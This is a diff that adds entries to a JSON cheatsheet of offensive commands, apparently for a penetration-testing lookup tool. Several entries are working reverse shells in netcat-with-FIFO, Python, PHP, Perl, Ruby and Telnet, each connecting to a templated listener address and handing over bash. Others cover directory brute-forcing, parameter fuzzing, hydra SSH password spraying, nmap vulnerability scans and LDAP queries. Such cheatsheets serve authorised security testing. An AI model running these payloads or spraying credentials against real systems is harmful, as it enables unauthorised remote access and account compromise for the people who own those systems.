@@ -12947,5 +12947,270 @@
       "all",
       "utilities"
     ]
+  },
+  {
+    "title": "nc",
+    "description": "Connect back with an outbound FIFO-backed netcat reverse shell",
+    "command": "rm -f /tmp/f; mkfifo /tmp/f; cat /tmp/f | /bin/bash -i 2>&1 | nc {{local_ip}} {{port}} > /tmp/f",
+    "keywords": [
+      "reverse",
+      "shell",
+      "fifo",
+      "netcat",
+      "nc",
+      "mkfifo",
+      "connect",
+      "back",
+      "outbound",
+      "client"
+    ]
+  },
+  {
+    "title": "gobuster",
+    "description": "Brute-force web paths with 15 threads and save the transcript under a directory-specific filename",
+    "command": "gobuster dir -u {{url}} -w {{wordlist}} -t 15 | tee \"{{host}}.$(basename \"$PWD\").gobuster.txt\"",
+    "keywords": [
+      "gobuster",
+      "dir",
+      "brute",
+      "force",
+      "web",
+      "paths",
+      "directories",
+      "threads",
+      "tee",
+      "save",
+      "transcript",
+      "wordlist",
+      "filename"
+    ]
+  },
+  {
+    "title": "gobuster",
+    "description": "Brute-force web paths with a comma-separated extension list and save an extension-specific transcript",
+    "command": "gobuster dir -u {{url}} -w {{wordlist}} -t 15 -x {{extensions}} | tee \"{{host}}.$(basename \"$PWD\").gobuster-extended.txt\"",
+    "keywords": [
+      "gobuster",
+      "dir",
+      "brute",
+      "force",
+      "web",
+      "paths",
+      "extensions",
+      "comma",
+      "separated",
+      "tee",
+      "save",
+      "transcript",
+      "wordlist"
+    ]
+  },
+  {
+    "title": "feroxbuster",
+    "description": "Run a recursive scan that backs off on errors and collects backups, extensions, and response words",
+    "command": "feroxbuster --auto-tune --collect-backups --collect-extensions --collect-words --scan-limit 3 -u {{url}} -w {{wordlist}}",
+    "keywords": [
+      "feroxbuster",
+      "recursive",
+      "scan",
+      "backups",
+      "extensions",
+      "words",
+      "auto-tune",
+      "scan-limit",
+      "collect",
+      "errors",
+      "response"
+    ]
+  },
+  {
+    "title": "wfuzz",
+    "description": "Fuzz a numeric POST parameter range with colored output",
+    "command": "wfuzz -c -z range,{{min}}-{{max}} -d \"{{params}}\" -X POST -u {{target}}",
+    "keywords": [
+      "wfuzz",
+      "fuzz",
+      "numeric",
+      "range",
+      "post",
+      "parameter",
+      "colored",
+      "output",
+      "http"
+    ]
+  },
+  {
+    "title": "hydra",
+    "description": "Try one password against a user list over SSH with 16 tasks",
+    "command": "hydra -L {{users_file}} -p {{password}} -t 16 {{host}} ssh",
+    "keywords": [
+      "hydra",
+      "password",
+      "spray",
+      "user",
+      "list",
+      "ssh",
+      "tasks",
+      "brute",
+      "force",
+      "login"
+    ]
+  },
+  {
+    "title": "nmap",
+    "description": "Run a verbose SYN, service, and default-script scan and save normal output under a target and directory filename",
+    "command": "sudo nmap -p {{ports}} -sS -sV -sC -v -oN \"{{host}}.$(basename \"$PWD\").nmap.txt\" {{host}}",
+    "keywords": [
+      "nmap",
+      "syn",
+      "service",
+      "version",
+      "default",
+      "script",
+      "verbose",
+      "scan",
+      "save",
+      "output",
+      "ports",
+      "filename"
+    ]
+  },
+  {
+    "title": "nmap",
+    "description": "Add the vulnerability script category to a verbose SYN, service, and default-script scan",
+    "command": "sudo nmap -p {{ports}} -sS -sV -sC -v --script=vuln -oN \"{{host}}.$(basename \"$PWD\").nmap.txt\" {{host}}",
+    "keywords": [
+      "nmap",
+      "vuln",
+      "vulnerability",
+      "script",
+      "category",
+      "verbose",
+      "syn",
+      "service",
+      "scan",
+      "save",
+      "output"
+    ]
+  },
+  {
+    "title": "rustscan",
+    "description": "Scan all ports with rustscan and hand the open ports to nmap for SYN, version, and default-script detection",
+    "command": "sudo rustscan -b 8192 -u 16384 -a {{host}} -- -sS -sV -sC -oN \"{{host}}.$(basename \"$PWD\").nmap.txt\"",
+    "keywords": [
+      "rustscan",
+      "scan",
+      "ports",
+      "nmap",
+      "syn",
+      "version",
+      "script",
+      "batch",
+      "ulimit",
+      "handoff",
+      "open"
+    ]
+  },
+  {
+    "title": "rustscan",
+    "description": "Retry a rustscan pass with a longer timeout and two tries before the nmap handoff",
+    "command": "sudo rustscan -t 3000 --tries 2 -b 8192 -u 16384 -a {{host}} -- -sS -sV -sC -oN \"{{host}}.$(basename \"$PWD\").nmap.txt\"",
+    "keywords": [
+      "rustscan",
+      "retry",
+      "timeout",
+      "tries",
+      "nmap",
+      "handoff",
+      "scan",
+      "ports",
+      "batch"
+    ]
+  },
+  {
+    "title": "ldapsearch",
+    "description": "Query LDAP with simple bind, unwrapped LDIF output, and an explicit base DN",
+    "command": "ldapsearch -o ldif_wrap=no -xLLLH ldap://{{host}} -D '{{domain}}\\{{username}}' -w '{{password}}' -b \"{{base_dn}}\" '(samaccountname={{username}})'",
+    "keywords": [
+      "ldapsearch",
+      "ldap",
+      "query",
+      "simple",
+      "bind",
+      "ldif",
+      "base",
+      "dn",
+      "samaccountname",
+      "unwrapped"
+    ]
+  },
+  {
+    "title": "python",
+    "description": "Start a Python PTY reverse shell",
+    "command": "python -c 'import os,pty,socket;s=socket.socket();s.connect((\"{{local_ip}}\",int(\"{{port}}\")));[os.dup2(s.fileno(),fd) for fd in (0,1,2)];pty.spawn(\"/bin/bash\")'",
+    "keywords": [
+      "reverse",
+      "shell",
+      "python",
+      "pty",
+      "socket",
+      "connect",
+      "interactive"
+    ]
+  },
+  {
+    "title": "php",
+    "description": "Start a PHP reverse shell with fsockopen",
+    "command": "php -r '$sock=fsockopen(\"{{local_ip}}\",\"{{port}}\");exec(\"/bin/bash -i <&3 >&3 2>&3\");'",
+    "keywords": [
+      "reverse",
+      "shell",
+      "php",
+      "fsockopen",
+      "socket",
+      "connect",
+      "bash"
+    ]
+  },
+  {
+    "title": "perl",
+    "description": "Start a Perl socket reverse shell",
+    "command": "perl -e 'use Socket;$i=\"{{local_ip}}\";$p={{port}};socket(S,PF_INET,SOCK_STREAM,getprotobyname(\"tcp\"));if(connect(S,sockaddr_in($p,inet_aton($i)))){open(STDIN,\">&S\");open(STDOUT,\">&S\");open(STDERR,\">&S\");exec(\"/bin/bash -i\");};'",
+    "keywords": [
+      "reverse",
+      "shell",
+      "perl",
+      "socket",
+      "connect",
+      "bash"
+    ]
+  },
+  {
+    "title": "ruby",
+    "description": "Start a Ruby reverse shell that executes each received line and returns the output",
+    "command": "ruby -rsocket -e 'exit if fork;c=TCPSocket.new(\"{{local_ip}}\",\"{{port}}\");while(cmd=c.gets);IO.popen(cmd,\"r\"){|io|c.print io.read}end'",
+    "keywords": [
+      "reverse",
+      "shell",
+      "ruby",
+      "socket",
+      "exec",
+      "output",
+      "line"
+    ]
+  },
+  {
+    "title": "telnet",
+    "description": "Start a Telnet reverse shell through a temporary FIFO",
+    "command": "TF=$(mktemp -u); mkfifo \"$TF\" && telnet {{local_ip}} {{port}} 0<\"$TF\" | /bin/bash 1>\"$TF\"",
+    "keywords": [
+      "reverse",
+      "shell",
+      "telnet",
+      "fifo",
+      "mktemp",
+      "temporary",
+      "connect"
+    ]
   }
 ]
